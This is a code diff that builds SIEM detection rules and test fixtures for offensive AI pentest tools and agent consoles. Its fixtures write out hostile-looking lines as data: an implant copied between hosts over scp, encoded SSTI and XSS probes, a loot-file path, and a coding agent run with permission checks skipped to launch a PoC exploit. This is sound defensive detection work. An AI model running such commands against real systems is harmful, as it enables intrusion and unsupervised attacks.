+                  (["TD_SIEM_U46_HERMES_RESULTS_WEB", "TD_SIEM_U46_HERMES_RESULTS_PROXY"], [hz(0, "/root/.hermes/loot/x.txt")]),
+                  ([], [hz(0, "/root/hermes/loot/x.txt")])]))
+
+    out.append(dict(unit="U46", ref=fw("hexstrike-redteam", "01-hexstrike-redteam-on-a-host.kql:28-31"),
+                    anchor='ProcessCommandLine has_any ("configure_mcp.sh", "setup_hexstrike_venv.sh", "install_system_deps.sh")', rules=[
+        own("TD_SIEM_U46_HEXSTRIKE_SETUP", "Hexstrike-redteam venv setup script ran", "MEDIUM", "T1059.004", proc,
+            {"setup": [[c("CommandLine", ["contains"], "setup_hexstrike_venv.sh")]]}, "setup", None),
+        own("TD_SIEM_U46_HEXSTRIKE_INSTALL_SCRIPTS", "Hexstrike-redteam install script name (configure_mcp.sh or install_system_deps.sh) ran", "LOW", "T1059.004", proc,
+            {"setup": [[c("CommandLine", ["contains"], "configure_mcp.sh", "install_system_deps.sh")]]}, "setup", None,
+            desc="Generic script names other projects also use. The hexstrike_mcp.py half of the branch is in TD_PROC_CREATION_LNX_HEXSTRIKE_SERVER_OR_MCP_CLIENT.")],
+        fixtures=[(["TD_SIEM_U46_HEXSTRIKE_SETUP"], [p1(0, "bash ./setup_hexstrike_venv.sh", image="/usr/bin/bash")]),
+                  (["TD_SIEM_U46_HEXSTRIKE_INSTALL_SCRIPTS"], [p1(0, "bash ./install_system_deps.sh", image="/usr/bin/bash")]),
+                  ([], [p1(0, "bash ./setup_venv.sh", image="/usr/bin/bash")])]))
+
+    out.append(dict(unit="U46", ref=fw("incalmo", "02-incalmo-implant-and-commands-on-your-hosts.kql:15-44"),
+                    anchor='FileName in~ ("sandcat_tmp.go", "kill_agent.sh")', rules=[
+        own("TD_SIEM_U46_INCALMO_SANDCAT", "Sandcat implant sandcat.go-linux named on a command line (Incalmo spread)", "MEDIUM", "T1570", proc,
+            {"spread": [[c("CommandLine", ["contains"], "sandcat.go-linux")]]}, "spread", None,
+            desc="The other spread markers are in TD_PROC_CREATION_LNX_INCALMO_IMPLANT_START."),
+        own("TD_SIEM_U46_INCALMO_KILL_AGENT", "kill_agent.sh written (Incalmo implant cleanup script)", "LOW", "T1105", fev,
+            {"file": [[c("TargetFilename", ["endswith"], *ends("kill_agent.sh"))]]}, "file", None,
+            desc="A generic file name; check the writer.")],
+        fixtures=[(["TD_SIEM_U46_INCALMO_SANDCAT"], [p1(0, "scp /tmp/sandcat.go-linux root@10.0.0.6:/tmp/splunkd", image="/usr/bin/scp")]),
+                  ([], [p1(0, "scp /tmp/sandcat.go root@10.0.0.6:/tmp/splunkd", image="/usr/bin/scp")]),
+                  (["TD_SIEM_U46_INCALMO_KILL_AGENT"], [f11(0, "/tmp/kill_agent.sh")]),
+                  ([], [f11(0, "/tmp/kill_agents.sh")])]))
+
+    inc = ["/get_llm_agent_action", "/start_llm_agent_action", "/stream_llm_agent_logs", "/update_environment_state", "/send_manual_command",
+           "/get_initial_environment", "/available_strategies", "/running_strategies", "/get_api_usage"]
+    out.append(dict(unit="U46", ref=fw("incalmo", "03-incalmo-c2-protocol-and-api-in-network-logs.kql:11-21"),
+                    anchor='"/send_manual_command", "/get_initial_environment", "/available_strategies", "/running_strategies", "/get_api_usage"', rules=[
+        own("TD_SIEM_U46_INCALMO_API_WEB", "Incalmo C2 API path in a web server log", "LOW", "T1071.001", webs,
+            {"path": [[c("cs-uri-stem", ["cased"], *inc)]]}, "path", None,
+            desc="Whole-path match as in the hunt. The POST /beacon, /file/download and /agent/download branch is left out: those paths are shared with Caldera and ordinary sites."),
+        own("TD_SIEM_U46_INCALMO_API_PROXY", "Incalmo C2 API path (strategies, API usage) through the proxy", "LOW", "T1071.001", prx,
+            {"path": [[c("c-uri", ["re"], r"^(https?://[^/?#]+)?/(available_strategies|running_strategies|get_api_usage)([?#]|$)")]]}, "path", None,
+            desc="TD_PROXY_INCALMO_C2_API covers the other six paths.")],
+        fixtures=[(["TD_SIEM_U46_INCALMO_API_WEB"], [web(0, ip, "/get_llm_agent_action")]),
+                  ([], [web(0, ip, "/get_llm_agent_actions")]),
+                  (["TD_SIEM_U46_INCALMO_API_WEB", "TD_SIEM_U46_INCALMO_API_PROXY"], [hz(0, "/available_strategies", port=8888)]),
+                  ([], [hz(0, "/api/available_strategies", port=8888)])]))
+
+    probe = r"(?i)(7919191(\||%7c)add|data-p(=|%3d)m[0-9a-f]{10}(>|%3e)|7919(\*|%2a)6841)"
+    out.append(dict(unit="U46", ref=fw("mergen", "02-mergen-markers-in-web-and-proxy-logs.kql:10-19"),
+                    anchor='let Probe = @"(?i)(7919191', rules=[
+        own("TD_SIEM_U46_MERGEN_PROBE_WEB", "Mergen SSTI or XSS probe in a web request", "MEDIUM", "T1190", webs,
+            {"probe": [[c("cs-uri-stem", ["re"], probe)], [c("cs-uri-query", ["re"], probe)]]}, "probe", None,
+            desc="The plain forms 7919191 and data-p=m are also IOC values; this adds the URL-encoded forms."),
+        own("TD_SIEM_U46_MERGEN_PROBE_PROXY", "Mergen probe or mergen user agent through the proxy", "MEDIUM", "T1190", prx,
+            {"probe": [[c("c-uri", ["re"], probe)]], "ua": [[c("c-useragent", ["cased"], "mergen")], [c("c-useragent", ["startswith"], "mergen/")]]},
+            "probe or ua", None)],
+        fixtures=[(["TD_SIEM_U46_MERGEN_PROBE_WEB"], [web(0, ip, "/p?name=%7B%7B7919191%7Cadd:6841%7D%7D")]),
+                  ([], [web(0, ip, "/p?name=7919191")]),
+                  (["TD_SIEM_U46_MERGEN_PROBE_WEB", "TD_SIEM_U46_MERGEN_PROBE_PROXY"], [hz(0, "/p?q=%3Cb%20data-p%3Dm0123456789%3E")]),
+                  (["TD_SIEM_U46_MERGEN_PROBE_PROXY"], [hz(0, "/", ua="mergen/0.4")]),
+                  ([], [hz(0, "/p?q=data-p=m0123", ua="merge/0.4")])]))
+
+    ports = [[c("id.resp_p", [], "8443", "8666", "8765")], [c("dest_port", [], "8443", "8666", "8765")], [c("c-uri", ["contains"], ":8443/")]]
+    play = [[c("c-uri", ["contains"], "/api/v1/graphql/playground")]]
+    out.append(dict(unit="U46", ref=fw("pentagi", "05-pentagi-console-traffic-in-proxy-logs.kql:15-24"),
+                    anchor='RequestURL contains "/api/v1/graphql/playground", "PentAGI GraphQL playground"', rules=[
+        own("TD_SIEM_U46_PENTAGI_PLAYGROUND", "PentAGI GraphQL playground opened through the proxy", "MEDIUM", "T1071.001", prx,
+            {"play": play}, "play", None),
+        own("TD_SIEM_U46_PENTAGI_CONSOLE_API", "PentAGI console info or GraphQL endpoint on its ports through the proxy", "LOW", "T1071.001", prx,
+            {"api": [[c("c-uri", ["contains"], "/api/v1/info", "/api/v1/graphql")]], "port": ports, "play": play}, "api and port and not play", None,
+            desc="The port comes from id.resp_p (Zeek) or dest_port (Suricata EVE), or a URL with :8443/. Other consoles answer /api/v1/info on 8443 too.")],
+        fixtures=[(["TD_SIEM_U46_PENTAGI_PLAYGROUND"], [hz(0, "/api/v1/graphql/playground", port=8443)]),
+                  (["TD_SIEM_U46_PENTAGI_CONSOLE_API"], [hz(0, "/api/v1/info", port=8443)]),
+                  ([], [hz(0, "/api/v1/info", port=443)])]))
+
+    out.append(dict(unit="U46", ref=fw("pentest-harness", "01-pentest-harness-on-a-host.kql:20-24"),
+                    anchor='ProcessCommandLine has_any ("apps/cli/lib/bin.js", "apps/cli/lib/index.js") and ProcessCommandLine has " web"', rules=[
+        own("TD_SIEM_U46_PENTEST_HARNESS_WEB", "Pentest Harness built CLI started with its web UI", "LOW", "T1588.002", proc,
+            {"web": [[c("CommandLine", ["contains"], "apps/cli/lib/bin.js", "apps/cli/lib/index.js"), c("CommandLine", ["contains"], " web")]]}, "web", None,
+            desc="apps/cli/lib/ is a common monorepo layout, so the path alone is weak.")],
+        fixtures=[(["TD_SIEM_U46_PENTEST_HARNESS_WEB"], [p1(0, "node apps/cli/lib/bin.js web --port 2323", image="/usr/bin/node")]),
+                  ([], [p1(0, "node apps/cli/lib/bin.js run", image="/usr/bin/node")])]))
+
+    trial = r"/api/runs/trial-[0-9a-f]{12}--(supervisor-r\d+|executor-)"
+    out.append(dict(unit="U46", ref=fw("pentestgpt", "03-pentestgpt-telemetry-and-inspector-in-network-logs.kql:30-37"),
+                    anchor=r'csUriStem matches regex @"^/api/runs/trial-[0-9a-f]{12}--(supervisor-r\d+|executor-)"', rules=[
+        own("TD_SIEM_U46_PENTESTGPT_INSPECTOR_WEB", "UnifiedAgent Inspector page for a PentestGPT run on a web server", "MEDIUM", "T1071.001", webs,
+            {"run": [[c("cs-uri-stem", ["re"], "^" + trial)]]}, "run", None),
+        own("TD_SIEM_U46_PENTESTGPT_INSPECTOR_PROXY", "UnifiedAgent Inspector page for a PentestGPT run through the proxy", "MEDIUM", "T1071.001", prx,
+            {"run": [[c("c-uri", ["re"], trial)]]}, "run", None)],
+        fixtures=[(["TD_SIEM_U46_PENTESTGPT_INSPECTOR_WEB"], [web(0, ip, "/api/runs/trial-0123456789ab--supervisor-r2")]),
+                  ([], [web(0, ip, "/x/api/runs/trial-0123456789ab--supervisor-r2")]),
+                  (["TD_SIEM_U46_PENTESTGPT_INSPECTOR_WEB", "TD_SIEM_U46_PENTESTGPT_INSPECTOR_PROXY"], [hz(0, "/api/runs/trial-0123456789ab--executor-7f")]),
+                  ([], [hz(0, "/api/runs/trial-0123456789--executor-7f")])]))
+
+    out.append(dict(unit="U46", ref=fw("redamon", "01-redamon-on-a-host.kql:15-31"),
+                    anchor='"redamon-nuclei-", "/opt/mcp_servers/run_servers.py"', rules=[
+        own("TD_SIEM_U46_REDAMON_SANDBOX", "RedAmon httpx or nuclei sandbox container on a command line", "MEDIUM", "T1588.002", proc,
+            {"stack": [[c("CommandLine", ["contains"], "redamon-httpx-", "redamon-nuclei-")]]}, "stack", None,
+            desc="The other stack names are in TD_PROC_CREATION_REDAMON_STACK_OR_TUNNEL."),
+        own("TD_SIEM_U46_REDAMON_FILES", "RedAmon files under /tmp/redamon/ or .redamon-deploy, or redamon.sh", "MEDIUM", "T1588.002", fev,
+            {"file": [[c("TargetFilename", ["startswith"], "/tmp/redamon/")], [c("TargetFilename", ["contains"], "/.redamon-deploy/")],
+                      [c("TargetFilename", ["endswith"], *ends("redamon.sh"))]]}, "file", None)],
+        fixtures=[(["TD_SIEM_U46_REDAMON_SANDBOX"], [p1(0, "docker run --rm --name redamon-httpx-4f2a projectdiscovery/httpx", image="/usr/bin/docker")]),
+                  ([], [p1(0, "docker run --rm --name httpx-4f2a projectdiscovery/httpx", image="/usr/bin/docker")]),
+                  (["TD_SIEM_U46_REDAMON_FILES"], [f11(0, "/tmp/redamon/scan-1/targets.txt")]),
+                  ([], [f11(0, "/var/tmp/redamon/scan-1/targets.txt")])]))
+
+    out.append(dict(unit="U46", ref=fw("shannon", "01-shannon-on-a-host.kql:34-40"),
+                    anchor='"cli.config.json", "stealth.js", "config.toml"', rules=[
+        own("TD_SIEM_U46_SHANNON_BROWSER_FILES", "Shannon stealth.js or cli.config.json outside its default .playwright folder", "MEDIUM", "T1588.002", fev,
+            {"file": [[c("TargetFilename", ["re"], r"[/\\]\.shannon[/\\](.*[/\\])?(?i:stealth\.js|cli\.config\.json)$")]],
+             "known": [[c("TargetFilename", ["re"], r"[/\\]\.shannon[/\\]\.playwright[/\\](cli\.config\.json|scripts[/\\]stealth\.js)$")]]},
+            "file and not known", None,
+            desc="The default location is in TD_FILE_EVENT_SHANNON_WORKSPACE_FILES, so it is excluded here.")],
+        fixtures=[(["TD_SIEM_U46_SHANNON_BROWSER_FILES"], [f11(0, "/home/op/.shannon/browser/stealth.js", image="/usr/bin/node")]),
+                  ([], [f11(0, "/home/op/.shannon/.playwright/scripts/stealth.js", image="/usr/bin/node")]),
+                  ([], [f11(0, "/home/op/.shannon/browser/stealth.json", image="/usr/bin/node")])]))
+
+    out.append(dict(unit="U46", ref=fw("virga", "03-virga-beacons-and-console-in-proxy-and-web-logs.kql:17-24"),
+                    anchor=r'/api/sessions/[^/]+/(killswitch|beacon-config|chat|extensions)', rules=[
+        own("TD_SIEM_U46_VIRGA_SESSION_API", "Virga console session call (beacon-config, chat, extensions) through the proxy", "LOW", "T1071.001", prx,
+            {"api": [[c("c-uri", ["re"], r"/api/sessions/[^/]+/(beacon-config|chat|extensions)")]]}, "api", None,
+            desc="/api/forest, /killswitch and /mcp/events are IOC values. /mcp/message? is left out: it is the stock MCP SSE message path. "
+                 "chat and extensions are common words, so treat a match as a lead.")],
+        fixtures=[(["TD_SIEM_U46_VIRGA_SESSION_API"], [hz(0, "/api/sessions/7f3a/beacon-config")]),
+                  ([], [hz(0, "/api/sessions/7f3a/settings")])]))
+
+    vb_sub = ["cli.py vulnbot", "cli.py pentestgpt", "cli.py start -a", "cli.py init", "cli.py base"]
+    out.append(dict(unit="U46", ref=fw("vulnbot", "01-vulnbot-on-a-host.kql:27-36"),
+                    anchor='ProcessCommandLine has_any (" vulnbot", " pentestgpt", " start -a", "VulnBot/cli.py", "VulnBot\\\\cli.py")', rules=[
+        own("TD_SIEM_U46_VULNBOT_CLI", "VulnBot cli.py command line", "LOW", "T1588.002", proc,
+            {"cli": [[c("CommandLine", ["contains"], "cli.py")]],
+             "flag": [[c("CommandLine", ["contains"], " vulnbot", " pentestgpt", " start -a", "VulnBot/cli.py", "VulnBot\\cli.py")]],
+             "known": [[c("CommandLine", ["contains"], "vulnbot"), c("CommandLine", ["contains"], *vb_sub)]]},
+            "cli and flag and not known", None,
+            desc="Command lines TD_PROC_CREATION_VULNBOT_CLI already matches are excluded. cli.py start -a alone is weak."),
+        own("TD_SIEM_U46_VULNBOT_LOGS", "VulnBot API server or web UI log written", "LOW", "T1588.002", fev,
+            {"log": [[c("TargetFilename", ["contains"], "/logs/run_api_server_", "/logs/run_webui_")]]}, "log", None,
+            desc="VulnBot inherits these log names from Langchain-Chatchat, which writes them too. Auto-Pentest.log is an IOC value.")],
+        fixtures=[(["TD_SIEM_U46_VULNBOT_CLI"], [p1(0, "python VulnBot/cli.py run --target 10.0.0.5")]),
+                  ([], [p1(0, "python cli.py vulnbot -m 3")]),
+                  (["TD_SIEM_U46_VULNBOT_LOGS"], [f11(0, "/opt/VulnBot/logs/run_api_server_20261201.log")]),
+                  ([], [f11(0, "/opt/VulnBot/logs/api_server_20261201.log")])]))
+
+    kb = ["/knowledge_base/create_knowledge_base", "/knowledge_base/upload_docs", "/knowledge_base/search_docs", "/knowledge_base/download_doc",
+          "/knowledge_base/delete_knowledge_base"]
+    out.append(dict(unit="U46", ref=fw("vulnbot", "03-vulnbot-api-and-model-downloads-in-proxy-logs.kql:14-24"),
+                    anchor='"/knowledge_base/search_docs", "/knowledge_base/download_doc", "/knowledge_base/delete_knowledge_base"', rules=[
+        own("TD_SIEM_U46_VULNBOT_KB_WEB", "VulnBot knowledge base API path in a web server log", "LOW", "T1071.001", webs,
+            {"kb": [[c("cs-uri-stem", ["contains"], *kb)]]}, "kb", None,
+            desc="Langchain-Chatchat serves the same paths. /knowledge_base/list_knowledge_bases is an IOC value; the model download branch is context only upstream."),
+        own("TD_SIEM_U46_VULNBOT_KB_PROXY", "VulnBot knowledge base API path through the proxy", "LOW", "T1071.001", prx,
+            {"kb": [[c("c-uri", ["contains"], *kb)]]}, "kb", None)],
+        fixtures=[(["TD_SIEM_U46_VULNBOT_KB_WEB"], [web(0, ip, "/knowledge_base/upload_docs", method="POST")]),
+                  ([], [web(0, ip, "/knowledge_base/upload", method="POST")]),
+                  (["TD_SIEM_U46_VULNBOT_KB_WEB", "TD_SIEM_U46_VULNBOT_KB_PROXY"], [hz(0, "/knowledge_base/search_docs", port=7861)]),
+                  ([], [hz(0, "/knowledge_base/search", port=7861)])]))
+
+    chy = r"/api/dashboard/stats|/api/executions/\d+/(transcript|log|writeup)|/api/writeups/\d+/generate"
+    out.append(dict(unit="U46", ref=fw("chying-agent", "03-chying-agent-dashboard-and-web-terminal-markers.kql:14-22"),
+                    anchor=r'let ApiPaths = @"/api/dashboard/stats', rules=[
+        own("TD_SIEM_U46_CHYING_API_WEB", "CHYing Agent dashboard API path in a web server log", "LOW", "T1071.001", webs,
+            {"api": [[c("cs-uri-stem", ["re"], chy)]]}, "api", None,
+            desc="/api/dashboard/stats is a common path, so treat a match as a lead."),
+        own("TD_SIEM_U46_CHYING_API_PROXY", "CHYing Agent dashboard API path through the proxy", "LOW", "T1071.001", prx,
+            {"api": [[c("c-uri", ["re"], chy)]]}, "api", None)],
+        fixtures=[(["TD_SIEM_U46_CHYING_API_WEB"], [web(0, ip, "/api/executions/12/writeup")]),
+                  ([], [web(0, ip, "/api/executions/latest/writeup")]),
+                  (["TD_SIEM_U46_CHYING_API_WEB", "TD_SIEM_U46_CHYING_API_PROXY"], [hz(0, "/api/writeups/3/generate")]),
+                  ([], [hz(0, "/api/writeups/3/view")])]))
+
+    dead = r"(?i)deadend7x7probe|deadendpassword|deadendtester|hacker2?(@|%40)straylabs\.ai"
+    dead_web = dead.replace("deadend7x7probe|", "")
+    out.append(dict(unit="U46", ref=fw("deadend-cli", "02-deadend-cli-markers-in-web-and-proxy-logs.kql:15-21"),
+                    anchor='let MarkerRegex = @"(?i)deadend7x7probe', rules=[
+        own("TD_SIEM_U46_DEADEND_MARKERS_WEB", "Deadend CLI test account or password marker in a web request", "MEDIUM", "T1595.002", webs,
+            {"marker": [[c("cs-uri-stem", ["re"], dead_web)], [c("cs-uri-query", ["re"], dead_web)]]}, "marker", None,
+            desc="deadend7x7probe is in TD_WEB_DEADEND_CLI_REFLECTION_MARKER. The plain markers are also IOC values; this adds hacker2 and the %40 form."),
+        own("TD_SIEM_U46_DEADEND_MARKERS_PROXY", "Deadend CLI probe, test account or password marker through the proxy", "MEDIUM", "T1595.002", prx,
+            {"marker": [[c("c-uri", ["re"], dead)]]}, "marker", None)],
+        fixtures=[(["TD_SIEM_U46_DEADEND_MARKERS_WEB"], [web(0, ip, "/register?email=hacker2%40straylabs.ai")]),
+                  ([], [web(0, ip, "/register?email=hacker2%40example.com")]),
+                  (["TD_SIEM_U46_DEADEND_MARKERS_PROXY"], [hz(0, "/s?q=deadend7x7probe")]),
+                  ([], [hz(0, "/s?q=deadend7x7")])]))
+
+    out.append(dict(unit="U46", ref=BSH + "01-ai-agent-in-auto-approve-mode-driving-attack-tools.kql:30-44",
+                    anchor='"ysoserial", "jwt_tool", "PayloadsAllTheThings", "/home/kali/pocs/"', rules=[
+        own("TD_SIEM_U46_AGENT_POC_PAYLOADS", "Coding agent ran a command from PayloadsAllTheThings or /home/kali/pocs/", "MEDIUM", "T1059", proc,
+            {"marker": [[c("CommandLine", ["contains"], "PayloadsAllTheThings", "/home/kali/pocs/")]],
+             "agent": [[c("ParentCommandLine", ["contains"], "shell-snapshots", "CLAUDE_CODE_SHELL_LAUNCHER_SCRIPT")],
+                       [c("ParentImage", ["re"], r"(?i)[/\\](claude|codex|qwen|kimi|opencode|hermes)(\.exe)?$")]]},
+            "marker and agent", None,
+            desc="The ByTree half of the hunt. The grandparent test and the ByAgentProcess join are left out: they need a process tree, not one record. "
+                 "TD_PROC_CREATION_LNX_CODING_AGENT_BYPASS_SPAWNS_ATTACK_TOOL covers the attack tool names.")],
+        fixtures=[(["TD_SIEM_U46_AGENT_POC_PAYLOADS"], [p1(0, "python3 /home/kali/pocs/cve.py http://10.0.0.5", pimg="/usr/local/bin/claude", pcmd="claude --dangerously-skip-permissions")]),
+                  ([], [p1(0, "python3 /home/kali/pocs/cve.py http://10.0.0.5", pimg="/usr/bin/bash", pcmd="bash -l")]),
+                  (["TD_SIEM_U46_AGENT_POC_PAYLOADS"], [p1(0, "cat PayloadsAllTheThings/SQL Injection/README.md", image="/usr/bin/cat",
+                                                          pcmd="/bin/bash -c source /root/.claude/shell-snapshots/snapshot-bash.sh")])]))
+    return out
+
+
+def siem_ports_listeners():
+    """U36 and U37: agent consoles and APIs listening or reached from elsewhere."""
+    # U36: Defender ListeningConnectionCreated branches as osquery listening_ports rows
+    # (frameworks/artex/osquery/artex.conf:29 columns: port, address, name, path, cmdline).
+    # InitiatingProcessFileName is the image file name, so a name test also accepts the
+    # last part of path (osquery's name can differ from the file, e.g. python3 for python3.11).
+    osq_ls = {"product": "osquery"}
+    lp = [[c("port", ["re"], r"^\d+$")]]  # a listening_ports row, not another query's
+
+    def port(*p):
+        return [[c("port", ["num"], *p)]]
+
+    def cmd(*v):
+        return [[c("cmdline", ["contains"], *v)]]
+
+    def fname(*names):
+        return [[c("name", [], *names)], [c("path", ["endswith"], *[s + n for n in names for s in ("/", "\\")])]]
+
+    def fname_re(rx):
+        return [[c("name", ["re"], f"(?i)^{rx}$")], [c("path", ["re"], rf"(?i)[/\\]{rx}$")]]
+
+    def lst(s, port, name, cmdline, path="/usr/bin/x", address="0.0.0.0"):
+        return osq(s, "listening_ports", port=str(port), address=address, name=name, path=path, cmdline=cmdline)
+
+    def u36(fw, ref, anchor, rules, fixtures):
+        return dict(unit="U36", ref=FSH + fw + "/sentinel/hunting/" + ref, anchor=anchor, rules=rules, fixtures=fixtures)
+
+    def rule(rid, title, sev, attack, sels, cond, **kw):
+        return own("TD_SIEM_U36_" + rid, title, sev, attack, osq_ls, sels, cond, None, **kw)
+
+    py = "/usr/bin/python3.11"
+    out = [
+        u36("aria-x", "01-aria-x-on-a-host.kql:27-32", 'ActionType == "ListeningConnectionCreated" and LocalPort == 8787', [
+            rule("ARIA_X", "ARIA-X console listening on port 8787", "MEDIUM", "T1588.002",
+                 {"port": port("8787"), "tool": cmd("aria_x", "aria-x")}, "port and tool",
+                 desc="Upstream labels a loopback address and a reachable one apart; the address column tells them apart here.")],
+            [(["TD_SIEM_U36_ARIA_X"], [lst(0, 8787, "python3", "python -m aria_x serve --host 0.0.0.0 --port 8787", py)]),
+             ([], [lst(0, 8788, "python3", "python -m aria_x serve --host 0.0.0.0 --port 8788", py)])]),
+        u36("agentic-bug-hunter", "01-agentic-bug-hunter-on-a-host.kql:41-45",
+            'LocalPort == 8777 and ActionType == "ListeningConnectionCreated" and InitiatingProcessCommandLine has "hunt_dashboard.py"', [
+            rule("AGENTIC_BUG_HUNTER", "Agentic Bug Hunter dashboard listening on port 8777", "MEDIUM", "T1588.002",
+                 {"port": port("8777"), "tool": cmd("hunt_dashboard.py")}, "port and tool")],
+            [(["TD_SIEM_U36_AGENTIC_BUG_HUNTER"], [lst(0, 8777, "python3", "python3 bughunter/tools/hunt_dashboard.py serve", py)]),
+             ([], [lst(0, 8778, "python3", "python3 bughunter/tools/hunt_dashboard.py serve", py)])]),
+        u36("artex", "28-artex-running-on-a-monitored-host.kql:44-52", '(LocalPort == 8789 and InitiatingProcessFileName =~ "artex-runner")', [
+            rule("ARTEX", "ARTEX console, recording proxy, sandbox runner or egress proxy listening on its port", "MEDIUM", "T1588.002",
+                 {"ui": port("8787", "8788"), "artex": [[c("name", [], "artex")], [c("path", ["endswith"], "/artex")]],
+                  "runner_port": port("8789"), "runner": fname("artex-runner"),
+                  "egress_port": port("3128", "1080"), "egress": fname("artex-egress-proxy")},
+                 "(ui and artex) or (runner_port and runner) or (egress_port and egress)",
+                 desc="Hunt 20's branch (any listener on 8787, 8790 or 8890) is the artex_console_listening query of "
+                      "frameworks/artex/osquery/artex.conf and is ported with that pack, not here.")],
+            [(["TD_SIEM_U36_ARTEX"], [lst(0, 8787, "artex", "/app/artex serve", "/app/artex")]),
+             (["TD_SIEM_U36_ARTEX"], [lst(0, 8789, "artex-runner", "artex-runner", "/usr/local/bin/artex-runner")]),
+             (["TD_SIEM_U36_ARTEX"], [lst(0, 3128, "artex-egress-pr", "artex-egress-proxy", "/usr/local/bin/artex-egress-proxy")]),
+             ([], [lst(0, 8789, "artex", "/app/artex serve", "/app/artex")]),
+             ([], [lst(0, 8787, "artex-runner", "artex-runner", "/usr/local/bin/artex-runner")])]),
+        u36("autopt", "01-autopt-on-a-host.kql:22-25", 'where InitiatingProcessFileName startswith "python" and InitiatingProcessCommandLine has "app.py"', [
+            rule("AUTOPT", "Python app.py listening on port 5000 (possible AutoPT console)", "LOW", "T1059.006",
+                 {"port": port("5000"), "python": fname_re(r"python[^/\\]*"), "tool": cmd("app.py")}, "port and python and tool")],
+            [(["TD_SIEM_U36_AUTOPT"], [lst(0, 5000, "python3", "python app.py", py)]),
+             ([], [lst(0, 5000, "python3", "python main.py", py)])]),
+        u36("breachweave", "01-breachweave-on-a-host.kql:17,30-36",
+            'InitiatingProcessCommandLine has "apps/cli/src/main.ts web" or InitiatingProcessFileName in~ (Binaries)', [
+            rule("BREACHWEAVE", "BreachWeave console listening (bun main.ts web or a tch-agent binary)", "MEDIUM", "T1588.002",
+                 {"lp": lp, "web": cmd("apps/cli/src/main.ts web"),
+                  "bin": fname("tch-agent-linux-x64", "tch-agent-darwin-arm64", "tch-agent-darwin-x64", "tch-agent-windows-x64.exe")},
+                 "lp and (web or bin)")],
+            [(["TD_SIEM_U36_BREACHWEAVE"], [lst(0, 3000, "bun", "bun run apps/cli/src/main.ts web", "/usr/local/bin/bun", "127.0.0.1")]),
+             (["TD_SIEM_U36_BREACHWEAVE"], [lst(0, 3000, "tch-agent-linux", "tch-agent-linux-x64 web",
+                                               "/root/.tch-agent/runtime/self/tch-agent-linux-x64", "127.0.0.1")]),
+             ([], [lst(0, 3000, "bun", "bun run apps/cli/src/main.ts serve", "/usr/local/bin/bun", "127.0.0.1")])]),
+        u36("burp-ai-agent", "01-burp-ai-agent-on-a-host.kql:17,37-41", 'LocalPort == 9876 and InitiatingProcessFileName in~ (JavaNames)', [
+            rule("BURP_AI_AGENT", "Burp's Java process listening on port 9876 (Custom AI Agent MCP server)", "LOW", "T1588.002",
+                 {"port": port("9876"), "java": fname("java", "java.exe", "javaw.exe", "BurpSuitePro", "BurpSuitePro.exe",
+                                                       "BurpSuiteCommunity", "BurpSuiteCommunity.exe")}, "port and java",
+                 desc="A non-loopback address means the extension's external access is on.")],
+            [(["TD_SIEM_U36_BURP_AI_AGENT"], [lst(0, 9876, "java", "java -jar burpsuite_pro.jar", "/usr/lib/jvm/java-21/bin/java", "127.0.0.1")]),
+             ([], [lst(0, 9877, "java", "java -jar burpsuite_pro.jar", "/usr/lib/jvm/java-21/bin/java", "127.0.0.1")])]),
+        u36("blitzstrike", "01-blitzstrike-on-a-host.kql:34-38", 'ActionType == "ListeningConnectionCreated" and InitiatingProcessCommandLine has "blitzstrike"', [
+            rule("BLITZSTRIKE", "Blitz Strike callback listener opened", "MEDIUM", "T1588.002",
+                 {"lp": lp, "tool": cmd("blitzstrike")}, "lp and tool")],
+            [(["TD_SIEM_U36_BLITZSTRIKE"], [lst(0, 41234, "node", "node /usr/lib/node_modules/blitzstrike/dist/index.js serve --mcp", "/usr/bin/node")]),
+             ([], [lst(0, 41234, "node", "node /srv/app/dist/index.js serve", "/usr/bin/node")])]),
+        u36("cairn", "03-cairn-server-dispatcher-and-workers-on-a-host.kql:32-37", 'ActionType == "ListeningConnectionCreated" and LocalPort == 8000', [
+            rule("CAIRN", "cairn or uvicorn server listening on port 8000 (Cairn server)", "LOW", "T1588.002",
+                 {"port": port("8000"), "tool": cmd("cairn", "uvicorn")}, "port and tool")],
+            [(["TD_SIEM_U36_CAIRN"], [lst(0, 8000, "cairn", "/usr/local/bin/python /usr/local/bin/cairn serve", "/usr/local/bin/python3.12")]),
+             ([], [lst(0, 8001, "cairn", "/usr/local/bin/python /usr/local/bin/cairn serve", "/usr/local/bin/python3.12")])]),
+        u36("chying-agent", "01-chying-agent-on-a-host.kql:38-43", "LocalPort in (8089, 8766)", [
+            rule("CHYING_AGENT", "Ghidra MCP services of the CHYing-agent tools container listening on 8089 or 8766", "MEDIUM", "T1588.002",
+                 {"port": port("8089", "8766"), "tool": cmd("GhidraMCPHeadlessServer", "bridge_mcp_ghidra.py")}, "port and tool")],
+            [(["TD_SIEM_U36_CHYING_AGENT"], [lst(0, 8766, "python3", "python3 bridge_mcp_ghidra.py --mcp-host 0.0.0.0 --mcp-port 8766", py)]),
+             ([], [lst(0, 8767, "python3", "python3 bridge_mcp_ghidra.py --mcp-host 0.0.0.0 --mcp-port 8767", py)])]),
+        u36("clearwing", "01-clearwing-on-a-host.kql:34-38", 'LocalPort in (8899, 8787) and InitiatingProcessCommandLine has "clearwing"', [
+            rule("CLEARWING", "Clearwing web UI or webhook listening on 8899 or 8787", "MEDIUM", "T1588.002",
+                 {"port": port("8899", "8787"), "tool": cmd("clearwing")}, "port and tool",
+                 desc="The hunt's second listener branch (ports 9999 to 10008 on a device that ran Clearwing) needs that device's "
+                      "process events and is not ported.")],
+            [(["TD_SIEM_U36_CLEARWING"], [lst(0, 8899, "clearwing", "/opt/cw/.venv/bin/python /opt/cw/.venv/bin/clearwing webui", py)]),
+             ([], [lst(0, 8898, "clearwing", "/opt/cw/.venv/bin/python /opt/cw/.venv/bin/clearwing webui", py)])]),
+        u36("cyber-harness", "01-cyber-harness-on-a-host.kql:20-21,45-49",
+            'ActionType == "ListeningConnectionCreated" and InitiatingProcessFileName in~ (Names)', [
+            rule("CYBER_HARNESS", "cyber-harness binary listening (Hub 8080, IOA 8765 by default)", "MEDIUM", "T1588.002",
+                 {"lp": lp, "bin": fname("cyber-scan", "cyber-scan.exe", "cyber-harness", "cyber-harness.exe", "cyber-audit", "cyber-audit.exe",
+                                          "aiscan", "aiscan.exe", "aiscan-full", "aiscan-full.exe")}, "lp and bin")],
+            [(["TD_SIEM_U36_CYBER_HARNESS"], [lst(0, 8080, "cyber-harness", "cyber-harness hub", "/usr/local/bin/cyber-harness")]),
+             ([], [lst(0, 8080, "cyber-scanner", "cyber-scanner hub", "/usr/local/bin/cyber-scanner")])]),
